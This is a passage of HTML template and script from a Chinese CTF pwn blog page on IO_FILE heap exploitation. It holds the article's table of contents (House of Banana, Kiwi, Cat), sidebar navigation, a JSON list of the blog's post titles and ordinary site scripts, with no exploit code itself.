href="#l-info-DT-FINI-ARRAYSZ-%EF%BC%9A"><span class="toc-number">5.4.1.</span> <span class="toc-text">l_info[DT_FINI_ARRAYSZ]：</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9ACTFSHOW-%E5%85%83%E6%97%A6%E6%B0%B4%E5%8F%8B%E6%9D%AF-2024-Heap-Harmony-Festivity"><span class="toc-number">5.5.</span> <span class="toc-text">例：CTFSHOW_元旦水友杯_2024_Heap_Harmony_Festivity</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E7%AE%80%E5%8D%95%E8%A7%A3%E9%87%8A-linkmap-%E4%B8%AD%E4%BC%AA%E9%80%A0%E7%9A%84%E6%95%B0%E6%8D%AE%EF%BC%9A"><span class="toc-number">5.5.1.</span> <span class="toc-text">简单解释 linkmap 中伪造的数据：</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E9%93%BE%EF%BC%9A"><span class="toc-number">5.6.</span> <span class="toc-text">利用链：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Kiwi%EF%BC%9A"><span class="toc-number">6.</span> <span class="toc-text">House Of Kiwi：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-Kiwi-%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF"><span class="toc-number">6.1.</span> <span class="toc-text">House of Kiwi 利用背景</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E5%8E%9F%E7%90%86%EF%BC%9A"><span class="toc-number">6.2.</span> <span class="toc-text">利用原理：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E8%A7%A6%E5%8F%91-malloc-assert"><span class="toc-number">6.2.1.</span> <span class="toc-text">触发 malloc_assert</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#malloc-assert"><span class="toc-number">6.2.2.</span> <span class="toc-text">malloc_assert</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#kiwi%E5%88%A9%E7%94%A8%E6%96%B9%E6%B3%95%E6%80%BB%E7%BB%93"><span class="toc-number">6.3.</span> <span class="toc-text">kiwi利用方法总结</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%BE%E4%B8%AA%E4%BE%8B%E5%AD%90%EF%BC%9Anepctf-2021-NULL-FXCK"><span class="toc-number">6.4.</span> <span class="toc-text">举个例子：nepctf-2021 NULL_FXCK</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Cat%EF%BC%9A"><span class="toc-number">7.</span> <span class="toc-text">House Of Cat：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-Of-Cat-%E7%9A%84%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF%EF%BC%9A"><span class="toc-number">7.1.</span> <span class="toc-text">House Of Cat 的利用背景：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-cat-%E5%A4%A7%E8%87%B4%E5%88%A9%E7%94%A8%E8%8C%83%E5%9B%B4%EF%BC%9A"><span class="toc-number">7.2.</span> <span class="toc-text">House of cat 大致利用范围：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#House-of-cat-%E5%88%A9%E7%94%A8%E5%8E%9F%E7%90%86%EF%BC%9A"><span class="toc-number">7.3.</span> <span class="toc-text">House of cat 利用原理：</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E8%A7%A6%E5%8F%91-malloc-assert%EF%BC%9A"><span class="toc-number">7.3.1.</span> <span class="toc-text">触发 malloc_assert：</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9A-%E5%BC%BA%E7%BD%91%E6%9D%AF2022-house-of-cat"><span class="toc-number">7.4.</span> <span class="toc-text">例：[强网杯2022]house_of_cat</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9A%E7%A5%9E%E4%B9%8B%E4%B8%80%E6%89%8B%EF%BC%9A"><span class="toc-number">7.5.</span> <span class="toc-text">例：神之一手：</span></a></li></ol></li></ol>
+</div>
+</div>
+        <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/HFTTC.github.io/avatar/head.jpg" data-sizes="auto" alt="HFTTC" class="lazyload">
+  <div class="sidebar-author-name">HFTTC</div>
+  <div class="sidebar-description">心之所向，无问西东</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">163</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+    <div class="icon-github sidebar-social-icon">
+      <a href=https://github.com/IDCM-svg itemprop="url" target="_blank" aria-label="github" rel="noopener nofollow noreferrer"></a>
+    </div>
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/catalog" aria-label="目录"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">目录</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/notice" aria-label="公告"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">公告</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+</div>
+</div>
+  </div>
+      <div class="sidebar-btn-wrapper">
+        <div class="sidebar-toc-btn current"></div>
+        <div class="sidebar-common-btn"></div>
+      </div>
+</nav>
+
+    </div>
+      <div class="site-search">
+        <div class="reimu-popup popup">
+          <div class="reimu-search">
+            <div class="reimu-search-input-icon"></div>
+            <div id="reimu-search-input"></div>
+            <div class="popup-btn-close"></div>
+          </div>
+          <div class="reimu-results">
+            <div id="reimu-stats"></div>
+            <div id="reimu-hits"></div>
+            <div id="reimu-pagination" class="reimu-pagination"></div>
+          </div>
+          <img class="reimu-bg" src="/HFTTC.github.io/images/reimu.png" loading="lazy" decoding="async" fetchpriority="low"/>
+        </div>
+      </div>
+    
+<script src="https://npm.webcache.cn/lazysizes@5.3.2/lazysizes.min.js" integrity="sha384-3gT&#x2F;vsepWkfz&#x2F;ff7PpWNUeMzeWoH3cDhm&#x2F;A8jM7ouoAK0&#x2F;fP&#x2F;9bcHHR5kHq2nf+e" crossorigin="anonymous"></script>
+
+
+<script src="/HFTTC.github.io/js/lazyload-local.js"></script>
+
+
+<script src="https://npm.webcache.cn/clipboard@2.0.11/dist/clipboard.min.js" integrity="sha384-J08i8An&#x2F;QeARD9ExYpvphB8BsyOj3Gh2TSh1aLINKO3L0cMSH2dN3E22zFoXEi0Q" crossorigin="anonymous"></script>
+
+
+
+
+<script src="/HFTTC.github.io/js/script.js"></script>
+
+<script>
+  window.__REIMU_MASCOT_SRC__ = '/HFTTC.github.io/images/reimu.png';
+  window.__REIMU_TAICHI_SRC__ = '/HFTTC.github.io/images/taichi.png';
+  window.__REIMU_ROOT__ = '/HFTTC.github.io/';
+  window.__REIMU_ACHIEVEMENTS__ = {"total":163,"categories":[{"key":"catalog","title":"知识总目录","total":163,"paths":["2026/08/29/CVE-2018-5767(Tenda AC15 15.03.1.16_multi)","2026/05/23/Alloc_to_Stack&ArbitaryAlloc","2026/05/23/Heap与Bins命令","2026/05/23/FastbinDOUBLEFREE","2026/05/23/HouseOfRabbit","2026/05/23/IO_FILE结构分析","2026/05/23/IO_FILE之FSOP链","2026/05/23/One-gadgets","2026/06/19/PHP-PWN d3ctf2024-pwnshell","2026/07/26/PWN-新生基础知识-1","2026/06/19/Pwn.college-Kernel-1-6","2026/08/05/PWN-新生基础知识-2","2026/06/19/SCTF2026 slang","2026/08/27/PWN-新生基础知识-3","2026/05/23/SSPLeak_libc2.27","2026/05/23/SetContentShellcode","2026/05/23/Shellcode利用原理及方法","2026/05/23/SetContentORWlibc-2.27","2026/05/23/TcachebinAttack基本介绍","2026/05/23/TcachePoisoning","2026/05/23/Tcachedup","2026/05/23/UnSortedbin_leak_libc_base","2026/09/29/Vivotek 摄像头 HTTP 缓冲区溢出漏洞","2026/06/09/[2024CISCN 初赛]ez_heap","2026/05/23/VMpwn","2026/06/09/[CISCN 2023] 烧烤摊儿","2026/06/09/[CISCN 2022 华东北]bigduck-2.33双打法","2026/05/23/fastbin错位伪造","2026/06/09/[CISCN 2023]StrangeTalkBot","2026/08/05/l3akctf2026","2026/05/23/libc_start_main","2026/05/23/main_arena结构","2026/08/05/lexington-informatics-tournament-ctf-2026","2026/05/23/realloc_hook劫持篡改gadgets","2026/08/05/nepctf-2026-pwn","2026/05/23/ret2textret2syscallret2libc","2026/06/19/ret2usr_smep绕过_kpti绕过 QWB2018-core","2026/05/23/一些常用函数的调用总结","2026/05/23/两种方法计算main_arena和environ之间的偏移","2026/05/23/内存空间的开辟与释放","2026/05/23/什么是Fork","2026/05/23/关于是否进行栈对齐的分析","2026/05/23/对于got和hook的讨论","2026/05/23/堆利用的总结--_","2026/05/23/堆利用_glibc内存管理","2026/05/23/可见字符shellcode","2026/05/23/栈保护全开的攻击手法(例)","2026/05/23/对于send和sendline的思考","2026/08/26/第九届宁波市网络安全&西湖论剑pwn-2026","2026/08/17/湾区杯2025-pwn","2026/05/23/特殊的栈溢出-整数溢出","2026/09/26/简单的MySQL注入","2026/05/23/绕过防御之击败PIE保护","2026/05/23/绕过防御之击败canary保护","2026/08/27/网鼎杯2024半决赛pwn","2026/08/12/西湖论剑 2025-pwn","2026/07/14/记一道朋友给的练习题","2026/08/10/黄鹤杯2026-pwn","2026/05/23/ARM-PWN/ROPEmporiumARMx32","2026/05/23/ARM-PWN/Shanghai2018_baby_arm","2026/05/23/C++PWN/[长城杯2024]novel1","2026/05/23/C++PWN/index","2026/05/23/ARM-PWN/index","2026/05/23/ChunkExtend&Overlapping/Overlap2.23libc例题","2026/05/23/C++PWN/[长城杯2024]anote","2026/05/23/ChunkExtend&Overlapping/index","2026/05/23/GO-PWN/[CISCN2023]shellwego","2026/05/23/HouseOfBotcake/index","2026/05/23/HouseOfBotcake/[CISCN2022]华东北赛区blueNSS","2026/05/23/HouseOfBanana/CTFSHOW_元旦水友杯_2024_Heap_Harmony_Festivity","2026/05/23/HouseOfCat/index","2026/05/23/GO-PWN/[CISCN2024]gostack","2026/05/23/HouseOfEinherjar/index","2026/05/23/HouseOfBanana/index","2026/05/23/HouseOfCat/[强网杯2022]HouseofCat","2026/05/23/HouseOfEinherjar/CTFHubHouseofEinherjar","2026/05/23/HouseOfEmma/index","2026/05/23/HouseOfForce（topchunk）/HouseOfForce例题","2026/05/23/HouseOfEmma/[湖湘杯2021]house_of_emma","2026/05/23/HouseOfForce（topchunk）/index","2026/05/23/HouseOfKiwi/index","2026/05/23/HouseOfMuney/[CISCN2023]muney","2026/05/23/HouseofApple2libc-2.35/index","2026/05/23/HouseofApple2libc-2.35/LitCTF2024heap-2.35","2026/05/23/HouseOfMuney/index","2026/05/23/HouseOfKiwi/nepctf-2021NULL_FXCK","2026/05/23/House_of_Spirit（FastbinAttack）/libc-2.35","2026/05/23/House_of_Spirit（FastbinAttack）/LCTF_2016Pwn200","2026/05/23/HouseofOrangeglibc-2.23/houseoforange_hitcon_2016","2026/05/23/House_of_Spirit（FastbinAttack）/index","2026/05/23/HouseofOrangeglibc-2.23/index","2026/05/23/HouseofRoman/de1ctf_2019_weapon","2026/05/23/HouseofRoman/index","2026/05/23/IO_2_1_stdout泄露libc/index","2026/05/23/KernelPWN/index","2026/05/23/HouseofRoman/npuctf_2020_bad_guy","2026/05/23/IO_2_1_stdout泄露libc/[2021长城杯]K1ng_in_h3Ap_I","2026/05/23/KernelPWN/[CISCN2017]kernel-babydriver","2026/06/09/LLVM-PWN/LLVM-PWN环境搭建与gdb调试","2026/05/23/LargebinAttack/index","2026/05/23/KernelPWN/初识KernelPWN","2026/06/09/LLVM-PWN/CISCN-2021 satool","2026/05/23/Off-By-One漏洞原理及利用/OFF-BY-NULLTcachebin","2026/05/23/LargebinAttack/0ctf_2018_heapstorm2","2026/05/23/Off-By-One漏洞原理及利用/OFF-BY-ONE例题分析","2026/05/23/PolarisCTF_2026_WEBPWN/httpd","2026/05/23/PolarisCTF_2026_WEBPWN/index","2026/05/23/SROP利用技巧/SROP链利用","2026/05/23/Off-By-One漏洞原理及利用/index","2026/05/23/SROP利用技巧/ORW+栈迁移SROP","2026/05/23/PolarisCTF_2026_WEBPWN/mini-mqtt","2026/05/23/SROP利用技巧/index","2026/05/23/Protobuf脱壳二进制/[CISCN2024]ez_buf","2026/05/23/SROP利用技巧/栈迁移SROP","2026/05/23/SeccompOrw读写权限漏洞利用/index","2026/05/23/Protobuf脱壳二进制/index","2026/05/23/SmallbinAttack/index","2026/05/23/SeccompOrw读写权限漏洞利用/pwnable.tworw例题","2026/05/23/Tcache_perthread_corruption/index","2026/05/23/SmallbinAttack/HouseOfLore","2026/05/23/SeccompOrw读写权限漏洞利用/[SWPUCTF2024秋季新生赛]不可名状的东西","2026/05/23/UAF_useafterfree/UseAfterFree例题分析","2026/05/23/Unlink漏洞原理及利用（Unsortedbin）/index","2026/05/23/Tcache_perthread_corruption/[CISCN2021初赛]lonelywolf","2026/05/23/Unlink漏洞原理及利用（Unsortedbin）/Unlink例题分析","2026/05/23/UAF_useafterfree/index","2026/05/23/UnsortedbinAttack基本介绍/index","2026/05/23/WEB-PWN/index","2026/05/23/UnsortedbinAttack基本介绍/UnSortedbinAttack例题分析","2026/06/01/WEB-PWN/[CISCN 2026初赛]minihttpd(47解)","2026/05/23/WEB-PWN/[GHCTF2025]FruitNinja","2026/05/23/environ利用/index","2026/05/23/glibc-2.35新增保护机制/glibc-2.32malloc()_unalignedtcachechunkdetected","2026/05/23/environ利用/SSPLeak&Fork","2026/05/23/malloc_stateHijacking劫持/index","2026/05/23/glibc-2.35新增保护机制/[ISCC2024]chaos_plus(堆栈结合)","2026/05/23/glibc-2.35新增保护机制/index","2026/05/23/ret2csucsu链利用/[SWPUCTF2024秋季新生赛]出题人你到底干了什么？","2026/05/23/malloc_stateHijacking劫持/[ISCC2024]shopping多线程堆libc-2.31","2026/05/23/ret2csucsu链利用/index","2026/05/23/条件竞争漏洞/[NISACTF2022]shop_pwn","2026/05/23/条件竞争漏洞/[NepCTF2025]time多线程栈","2026/05/23/栈迁移/栈迁移利用方法分析","2026/05/23/条件竞争漏洞/index","2026/05/23/格式化字符串利用方式/axb_2019_fmt64(格式化单字节修改--_x00截断）","2026/05/23/栈迁移/[HDCTF2023]Makewish","2026/05/23/格式化字符串利用方式/fmtstr__[HDCTF2023]Minions","2026/05/23/格式化字符串利用方式/index","2026/05/23/简单栈溢出ret2text/ret2text的深入分析","2026/05/23/栈迁移/index","2026/05/23/简单栈溢出ret2text/index","2026/12/08/cisco-rv340-rce","2026/12/08/ai-cli-agent-workflow","2026/12/08/fortigate-cve-2024-21762","2026/12/08/aflplusplus","2026/12/08/fortigate-lab","2026/12/08/house-of-basic-heap","2026/12/08/ollvm","2026/12/08/ret2dir-minilctf-2022","2026/12/08/iofile-heap-arsenal","2026/12/08/libc-base-tricks","2026/12/08/sudo-cve-2021-3156","2026/12/08/unicorn"]},{"key":"pwn","title":"pwn知识集结","total":112,"paths":["2026/12/08/iofile-heap-arsenal","2026/12/08/house-of-basic-heap","2026/12/08/libc-base-tricks","2026/05/23/简单栈溢出ret2text/index","2026/05/23/简单栈溢出ret2text/ret2text的深入分析","2026/05/23/Shellcode利用原理及方法","2026/05/23/可见字符shellcode","2026/05/23/ret2textret2syscallret2libc","2026/05/23/关于是否进行栈对齐的分析","2026/05/23/对于send和sendline的思考","2026/05/23/绕过防御之击败canary保护","2026/05/23/绕过防御之击败PIE保护","2026/05/23/格式化字符串利用方式/index","2026/05/23/格式化字符串利用方式/axb_2019_fmt64(格式化单字节修改--_x00截断）","2026/05/23/格式化字符串利用方式/fmtstr__[HDCTF2023]Minions","2026/05/23/特殊的栈溢出-整数溢出","2026/05/23/栈保护全开的攻击手法(例)","2026/05/23/One-gadgets","2026/05/23/栈迁移/index","2026/05/23/栈迁移/栈迁移利用方法分析","2026/05/23/栈迁移/[HDCTF2023]Makewish","2026/05/23/ret2csucsu链利用/index","2026/05/23/ret2csucsu链利用/[SWPUCTF2024秋季新生赛]出题人你到底干了什么？","2026/05/23/一些常用函数的调用总结","2026/05/23/SeccompOrw读写权限漏洞利用/index","2026/05/23/SeccompOrw读写权限漏洞利用/pwnable.tworw例题","2026/05/23/SeccompOrw读写权限漏洞利用/[SWPUCTF2024秋季新生赛]不可名状的东西","2026/05/23/什么是Fork","2026/05/23/SSPLeak_libc2.27","2026/05/23/environ利用/index","2026/05/23/environ利用/SSPLeak&Fork","2026/05/23/libc_start_main","2026/05/23/SROP利用技巧/index","2026/05/23/SROP利用技巧/SROP链利用","2026/05/23/SROP利用技巧/栈迁移SROP","2026/05/23/SROP利用技巧/ORW+栈迁移SROP","2026/05/23/条件竞争漏洞/index","2026/05/23/条件竞争漏洞/[NepCTF2025]time多线程栈","2026/05/23/条件竞争漏洞/[NISACTF2022]shop_pwn","2026/05/23/堆利用的总结--_","2026/05/23/堆利用_glibc内存管理","2026/05/23/内存空间的开辟与释放","2026/05/23/UAF_useafterfree/index","2026/05/23/UAF_useafterfree/UseAfterFree例题分析","2026/05/23/FastbinDOUBLEFREE","2026/05/23/fastbin错位伪造","2026/05/23/Off-By-One漏洞原理及利用/index","2026/05/23/Off-By-One漏洞原理及利用/OFF-BY-ONE例题分析","2026/05/23/Off-By-One漏洞原理及利用/OFF-BY-NULLTcachebin","2026/05/23/对于got和hook的讨论","2026/05/23/Heap与Bins命令","2026/05/23/ChunkExtend&Overlapping/index","2026/05/23/ChunkExtend&Overlapping/Overlap2.23libc例题","2026/05/23/Unlink漏洞原理及利用（Unsortedbin）/index","2026/05/23/Unlink漏洞原理及利用（Unsortedbin）/Unlink例题分析","2026/05/23/House_of_Spirit（FastbinAttack）/index","2026/05/23/House_of_Spirit（FastbinAttack）/LCTF_2016Pwn200","2026/05/23/House_of_Spirit（FastbinAttack）/libc-2.35","2026/05/23/Alloc_to_Stack&ArbitaryAlloc","2026/05/23/HouseOfForce（topchunk）/index","2026/05/23/HouseOfForce（topchunk）/HouseOfForce例题","2026/05/23/UnsortedbinAttack基本介绍/index","2026/05/23/UnsortedbinAttack基本介绍/UnSortedbinAttack例题分析","2026/05/23/UnSortedbin_leak_libc_base","2026/05/23/main_arena结构","2026/05/23/SmallbinAttack/index","2026/05/23/SmallbinAttack/HouseOfLore","2026/05/23/LargebinAttack/index","2026/05/23/LargebinAttack/0ctf_2018_heapstorm2","2026/05/23/IO_FILE结构分析","2026/05/23/IO_FILE之FSOP链","2026/05/23/HouseofOrangeglibc-2.23/index","2026/05/23/HouseofOrangeglibc-2.23/houseoforange_hitcon_2016","2026/05/23/TcachebinAttack基本介绍","2026/05/23/Tcachedup","2026/05/23/TcachePoisoning","2026/05/23/Tcache_perthread_corruption/index","2026/05/23/Tcache_perthread_corruption/[CISCN2021初赛]lonelywolf","2026/05/23/glibc-2.35新增保护机制/index","2026/05/23/glibc-2.35新增保护机制/[ISCC2024]chaos_plus(堆栈结合)","2026/05/23/glibc-2.35新增保护机制/glibc-2.32malloc()_unalignedtcachechunkdetected","2026/05/23/两种方法计算main_arena和environ之间的偏移","2026/05/23/realloc_hook劫持篡改gadgets","2026/05/23/HouseofApple2libc-2.35/index","2026/05/23/HouseofApple2libc-2.35/LitCTF2024heap-2.35","2026/05/23/IO_2_1_stdout泄露libc/index","2026/05/23/IO_2_1_stdout泄露libc/[2021长城杯]K1ng_in_h3Ap_I","2026/05/23/HouseofRoman/index","2026/05/23/HouseofRoman/npuctf_2020_bad_guy","2026/05/23/HouseofRoman/de1ctf_2019_weapon","2026/05/23/malloc_stateHijacking劫持/index","2026/05/23/malloc_stateHijacking劫持/[ISCC2024]shopping多线程堆libc-2.31","2026/05/23/SetContentShellcode","2026/05/23/SetContentORWlibc-2.27","2026/06/09/[CISCN 2022 华东北]bigduck-2.33双打法","2026/05/23/HouseOfRabbit","2026/05/23/HouseOfEinherjar/index","2026/05/23/HouseOfEinherjar/CTFHubHouseofEinherjar","2026/05/23/HouseOfBotcake/index","2026/05/23/HouseOfBotcake/[CISCN2022]华东北赛区blueNSS","2026/05/23/HouseOfBanana/index","2026/05/23/HouseOfBanana/CTFSHOW_元旦水友杯_2024_Heap_Harmony_Festivity","2026/05/23/HouseOfKiwi/index","2026/05/23/HouseOfKiwi/nepctf-2021NULL_FXCK","2026/05/23/HouseOfCat/index","2026/05/23/HouseOfCat/[强网杯2022]HouseofCat","2026/05/23/HouseOfEmma/index","2026/05/23/HouseOfEmma/[湖湘杯2021]house_of_emma","2026/05/23/HouseOfMuney/index","2026/05/23/HouseOfMuney/[CISCN2023]muney","2026/06/19/PHP-PWN d3ctf2024-pwnshell","2026/05/23/VMpwn"]},{"key":"iot","title":"IOT","total":10,"paths":["2026/12/08/sudo-cve-2021-3156","2026/12/08/aflplusplus","2026/12/08/cisco-rv340-rce","2026/12/08/fortigate-cve-2024-21762","2026/12/08/fortigate-lab","2026/09/29/Vivotek 摄像头 HTTP 缓冲区溢出漏洞","2026/08/29/CVE-2018-5767(Tenda AC15 15.03.1.16_multi)","2026/08/17/湾区杯2025-pwn","2026/05/23/ARM-PWN/ROPEmporiumARMx32","2026/05/23/ARM-PWN/Shanghai2018_baby_arm"]},{"key":"kernel","title":"Kernel","total":6,"paths":["2026/12/08/ret2dir-minilctf-2022","2026/05/23/KernelPWN/index","2026/05/23/KernelPWN/初识KernelPWN","2026/05/23/KernelPWN/[CISCN2017]kernel-babydriver","2026/06/19/Pwn.college-Kernel-1-6","2026/06/19/ret2usr_smep绕过_kpti绕过 QWB2018-core"]},{"key":"ai","title":"AI","total":1,"paths":["2026/12/08/ai-cli-agent-workflow"]},{"key":"android","title":"安卓逆向","total":2,"paths":["2026/12/08/unicorn","2026/12/08/ollvm"]},{"key":"intranet","title":"内网渗透","total":0,"paths":[]}]};
+</script>
+
+<script src="/HFTTC.github.io/js/delight.js"></script>
+
+
+  
+<script src="/HFTTC.github.io/js/aos.js"></script>
+
+  <script>
+    var aosInit = () => {
+      AOS.init({
+        duration: 1000,
+        easing: "ease",
+        once: true,
+        offset: 50,
+      });
+    };
+    if (document.readyState === 'loading') {
+      document.addEventListener('DOMContentLoaded', aosInit);
+    } else {
+      aosInit();
+    }
+  </script>
+
+
+<script src="/HFTTC.github.io/js/pjax_script.js" data-pjax></script>
+
+
+  
+<script src="/HFTTC.github.io/js/generator_search.js" defer></script>
+
+
+
+  <script>
+    var setupFirework = () => {
+      if (!false || !window.matchMedia('(max-width: 768px)').matches) {
+        window.firework && window.firework(JSON.parse('{"excludeElements":["a","button"],"particles":[{"shape":"circle","move":["emit"],"easing":"easeOutExpo","colors":["var(--red-1)","var(--red-2)","var(--red-3)","var(--red-4)"],"number":20,"duration":[1200,1800],"shapeOptions":{"radius":[16,32],"alpha":[0.3,0.5]}},{"shape":"circle","move":["diffuse"],"easing":"easeOutExpo","colors":["var(--red-0)"],"number":1,"duration":[1200,1800],"shapeOptions":{"radius":20,"alpha":[0.2,0.5],"lineWidth":6}}]}'));
+      }
+    }
+  </script>
+  
+<script src="https://npm.webcache.cn/mouse-firework@0.2.0/dist/index.umd.js" integrity="sha384-qi9WggRt19tv8Vc7pCHW3ulMNLwrn515zaLEWZjl1px07vz8+pUoWX8n1rgq282T" crossorigin="anonymous" onload="setupFirework()" defer></script>
+
+
+
+
+
+
+<div id="lazy-script">
+  <div>
+      
+      
+      <script data-pjax>
+        window.REIMU_POST = {
+          author: "HFTTC",
+          title: "IO_FILE 系列：堆 pwn 利用集结",
+          url: "https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/iofile-heap-arsenal/",
+          excerpt: "",
+          description: "",
+          stripContent: "最近在复习堆 pwn，总结的时候以写过的题目复习为主，或有疏漏，之后会逐步完善。文章内容主要是一些模版和运用方法，会减少一些基础描述，或许有一定的基础能够有更好的阅读体验感。  _IO_FILE 的基础知识_IO_FILE首先复习一下 __IO_FILE 结构体：通过 chain 域链接 stderr、stdout、stdin 的链表，链表的表头是 __IO_list_all，stderr，stdout，stdin，进程内所有的 __IO_FILE 结构会使用 chain 域互相连接形成一个链表",
+          date: "Tue Dec 08 2026 02:00:44 GMT+0800",
+          updated: "Tue Dec 08 2026 02:49:57 GMT+0800",
+          cover: "/HFTTC.github.io/images/pwn/covers/iofile-heap-arsenal.jpg",
+        };
+      </script>
+        
+<script src="/HFTTC.github.io/js/insert_highlight.js" data-pjax></script>
+
+      
+<script src="/HFTTC.github.io/js/tabs.js" data-pjax defer></script>
+
+      <script type="module" data-pjax>
+        (async () => {
+          const PhotoSwipeLightbox = (await safeImport("https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe-lightbox.esm.min.js", "sha384-DiL6M/gG+wmTxmCRZyD1zee6lIhawn5TGvED0FOh7fXcN9B0aZ9dexSF/N6lrZi/")).default;
+          const initPswp = (gallery, children) => {
+            if (_$$(`${gallery} ${children}`).length > 0) {
+              new PhotoSwipeLightbox({
+                gallery,
+                children,
+                pswpModule: () => safeImport("https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.esm.min.js", "sha384-WkkO3GCmgkC3VQWpaV8DqhKJqpzpF9JoByxDmnV8+oTJ7m3DfYEWX1fu1scuS4+s")
+              }).init();
+            }
+          }
+          const pswp = () => {
+            initPswp('.article-entry', 'a.article-gallery-item');
+            initPswp('.article-gallery', 'a.article-gallery-item');
+          }
+          pswp();
+        })();
+      </script>
+        
+
+<script data-pjax>
+  var loadScript = (src, integrity) => {
+    const script = document.createElement('script');
+    script.src = src;
+    if (integrity) script.integrity = integrity;
+    script.crossOrigin = 'anonymous';
+    return script;
+  };
+
+  var commentConfigKeys = ["utterances"];
+  var commentConfig = {
+    utterances: {
+      enable: true,
+      load: () => {
+        const container = document.querySelector('.utterances-comment'); 
+        if (!container) return;
+        container.style.display = 'block';
+
+        let theme = 'auto';
+        const parsedTheme = theme === 'auto' ? (document.documentElement.getAttribute('data-theme') === 'dark' ? 'github-dark' : 'github-light') : theme;
+
+        // 创建 utterances 脚本
+        const script = document.createElement('script');
+        script.src = 'https://utteranc.es/client.js';
+        script.setAttribute('repo', 'IDCM-svg/HFTTC.github.io');
+        script.setAttribute('issue-term', 'pathname');
+        script.setAttribute('theme', parsedTheme);
+        script.setAttribute('crossorigin', 'anonymous');
+        script.async = true;
+
+        // 清空容器（防止重复加载）并插入脚本
+        container.innerHTML = '';
+        container.appendChild(script);
+        if (theme === 'auto') {
+          const themeHandler = (e) => {
+            const iframe = container.querySelector('iframe.utterances-frame');
+            if (!iframe || !iframe.contentWindow) {
+              document.body.removeEventListener('reimu:theme-set', themeHandler);
+              return;
+            }
+            iframe.contentWindow.postMessage({ type: 'set-theme', theme: e.detail.isDark ? 'github-dark' : 'github-light' }, 'https://utteranc.es');
+          };
+          document.body.addEventListener('reimu:theme-set', themeHandler);
+        }
+      }
+    },
+  }
+  commentConfig.enable = commentConfigKeys.some(key => commentConfig[key].enable);
+
+  var defaultComment = '';
+  if (commentConfig.enable) {
+    // 1. 首先检查localStorage中是否有保存的评论类型
+    var savedCommentType = localStorage.getItem('commentType');
+    
+    // 2. 如果localStorage中有值且对应的评论系统可用，就使用它
+    if (savedCommentType) {
+      if (commentConfig[savedCommentType]?.enable) {
+        defaultComment = savedCommentType;
+      }
+    }
+    
+    // 3. 如果localStorage无效，检查配置的默认评论系统
+    if (!defaultComment) {
+      var configDefault = 'utterances';
+      if (commentConfig[configDefault]?.enable) {
+        defaultComment = configDefault;
+      }
+    }
+    
+    // 4. 如果前两项都无效，按指定顺序找到第一个可用的评论系统
+    if (!defaultComment) {
+      defaultComment = commentConfigKeys.find(sys => commentConfig[sys].enable) || '';
+    }
+  }
+  function loadComments() {
+    if (!commentConfig.enable) return;
+    const loadedComments = {
+      valine: false,
+      waline: false,
+      twikoo: false,
+      gitalk: false,
+      giscus: false,
+      utterances: false,
+      beaudar: false,
+      disqus: false,
+    };
+
+    // 隐藏所有评论容器
+    const hideAllComments = () => {
+      const commentContainers = document.querySelectorAll('.comment');
+      commentContainers.forEach(container => {
+        container.style.display = 'none';
+      });
+    };
+
+    // 按需加载评论系统
+    const loadCommentSystem = (type) => {
+      if (loadedComments[type]) {
+        // 如果已加载，只需显示对应容器
+        document.querySelector(`.${type}-comment`).style.display = 'block';
+        return;
+      }
+
